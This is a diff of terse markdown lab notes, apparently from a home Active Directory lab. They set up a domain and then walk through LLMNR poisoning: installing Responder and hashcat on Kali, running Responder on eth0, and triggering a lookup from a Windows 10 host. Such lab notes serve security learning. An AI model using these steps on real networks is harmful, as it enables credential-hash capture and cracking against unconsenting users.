@@ -1,27 +1,34 @@
 
-**Deploying domain,creating user&group,join vm**
+##**Deploying domain,creating user&group,join vm**
 
 Set ip
 
 Host only
+
 Off firewall
+
 Join domain
-**LLMNRpoisoning**
+
+
+##**LLMNRpoisoning**
 
 sudo apt update
 
-**kali**
+#**kali**
 sudo apt install responder hashcat -y
 
-open terminal in kali
+
+#open terminal in kali
 
 responder -I eth0 -dwv
 
-**in win 10**
+
+##in win 10
 
 win+R
 
 \\network\file
+
 **Kali**
 
 mkdir lopa
